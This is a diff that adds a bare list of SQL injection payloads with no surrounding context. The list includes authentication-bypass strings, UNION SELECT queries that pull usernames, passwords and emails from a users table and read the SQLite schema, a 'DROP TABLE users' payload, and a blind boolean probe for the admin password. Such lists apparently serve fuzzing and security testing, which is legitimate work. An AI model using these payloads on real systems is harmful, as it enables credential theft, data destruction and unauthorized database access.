@@ -1,0 +1,18 @@
+'
+''
+' OR '1'='1
+' OR 1=1--
+admin'--
+admin' #
+' OR 'x'='x' --
+" OR "1"="1
+') OR ('1'='1
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL,NULL,NULL--
+' UNION SELECT id,username,password,email FROM users--
+' UNION SELECT 1,name,sql,4 FROM sqlite_master--
+1 AND 1=1
+1 AND 1=2
+1 OR 1=1
+1; DROP TABLE users--
+1 AND (SELECT substr(password,1,1) FROM users WHERE username='admin')='A'
